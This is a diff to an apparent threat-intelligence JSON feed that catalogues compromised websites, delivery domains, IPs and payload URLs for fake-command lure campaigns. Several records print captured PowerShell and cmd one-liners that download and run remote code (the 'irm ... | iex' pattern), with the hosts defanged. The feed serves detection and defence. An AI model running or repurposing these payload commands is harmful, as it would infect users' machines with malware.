@@ -1,5 +1,95 @@
 [
   {
+    "UrlDomain": "www.casalivecz.it",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.53"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8yoyu0m2f0omlhspyafa1",
+    "ScannedAt": "2026-12-14T12:26:44.551000+00:00"
+  },
+  {
+    "UrlDomain": "aemt.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "162.241.61.238"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8rrmh0lpi0omlnxak9ngw",
+    "ScannedAt": "2026-12-14T12:21:21.400000+00:00"
+  },
+  {
+    "UrlDomain": "www.duamedica.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.29"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8k5ap0ldx0omlazio98sv",
+    "ScannedAt": "2026-12-14T12:15:25.902000+00:00"
+  },
+  {
+    "UrlDomain": "www.torrebarone.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.59"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8ivhf0l8a0omlyx0khfmr",
+    "ScannedAt": "2026-12-14T12:14:26.582000+00:00"
+  },
+  {
     "UrlDomain": "www.matteoseriolostudio.it",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -1732,36 +1822,5 @@
     ],
     "ReportId": "cmxhl0ty701fg0oml6ixvw98n",
     "ScannedAt": "2026-12-10T13:17:42.717000+00:00"
-  },
-  {
-    "UrlDomain": "www.heenacreation.co.in",
-    "DeliveryUrl": [
-      "workbrfr.com",
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "IP": [
-      "103.133.215.148"
-    ],
-    "Related": [
-      {
-        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ehoieaeetoold.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
-    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
   }
 ]
